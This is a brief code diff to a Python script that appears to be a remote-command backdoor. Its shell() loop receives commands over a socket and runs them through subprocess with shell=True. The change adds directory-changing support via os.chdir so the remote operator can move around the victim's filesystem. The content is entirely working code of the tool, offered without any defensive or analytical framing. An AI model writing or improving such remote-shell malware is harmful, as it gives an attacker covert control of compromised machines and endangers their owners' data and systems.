@@ -1,3 +1,4 @@
+import os
 import socket
 import time
 import json
@@ -36,6 +37,8 @@ def shell():
         command = reliableRecv()
         if command.lower() == 'exit':
             break
+        elif command[:3].lower() == 'cd ':
+            os.chdir(command[3:])
         else:
             execute = subprocess.Popen(command, 
                                        shell=True, 
